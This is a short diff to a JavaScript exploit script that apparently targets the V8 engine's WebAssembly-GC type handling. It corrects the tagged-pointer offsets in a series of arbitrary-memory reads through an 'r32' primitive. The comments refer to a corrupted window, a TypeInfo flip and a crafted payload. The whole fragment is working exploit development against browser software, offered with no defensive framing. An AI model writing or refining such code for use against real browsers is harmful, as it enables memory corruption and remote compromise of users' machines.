@@ -100,14 +100,16 @@ print('CONTROL untouched=' + (r32(oB) === mapB &&
 // Read the externref encoding and craft the source payload while the array is
 // still an ordinary i8 array; tier-up and the TypeInfo flip happen afterwards so
 // no recompilation or allocation can interleave with the corrupted window.
+// Tagged pointer values carry the low tag bit, so a field at untagged offset N
+// sits at (tagged + N - 1); read through the untagged cage offset.
 print('R1 oR=' + oR + ' refMap=' + r32(oR));
-const refTi = r32(r32(oR) + 0x14);
+const refTi = r32(r32(oR) + 0x14 - 1);
 print('R2 refTi=' + refTi);
-const refElem = r32(refTi + 0x8);
+const refElem = r32(refTi + 0x8 - 1);
 print('R3 refElem=' + refElem);
-const ti = r32(mapA + 0x14);
+const ti = r32(mapA + 0x14 - 1);
 print('R4 ti=' + ti);
-const oldElem = r32(ti + 0x8);
+const oldElem = r32(ti + 0x8 - 1);
 print('S1 refElem=' + refElem + ' oldElem=' + oldElem + ' ti=' + ti);
 
 const kHuge = 0x01000000;            // 16 Mi elements
